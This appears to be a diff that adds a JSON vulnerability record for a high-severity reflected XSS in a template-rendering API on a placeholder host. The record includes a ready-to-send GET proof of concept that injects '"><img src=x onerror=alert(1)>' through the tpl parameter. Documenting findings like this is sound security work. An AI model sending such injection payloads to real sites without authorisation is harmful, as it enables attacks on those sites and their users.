@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0014",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "模板渲染接口属性注入 XSS",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "www.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://www.example.com/api/render?tpl=%22%3E%3Cimg%20src=x%20onerror=alert(1)%3E",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://www.example.com/"
+    },
+    "query": {"tpl": "\"><img src=x onerror=alert(1)>"},
+    "client_ip": "198.51.100.77"
+  },
+  "description": "tpl 参数回显到 HTML 属性，可闭合属性注入事件"
+}
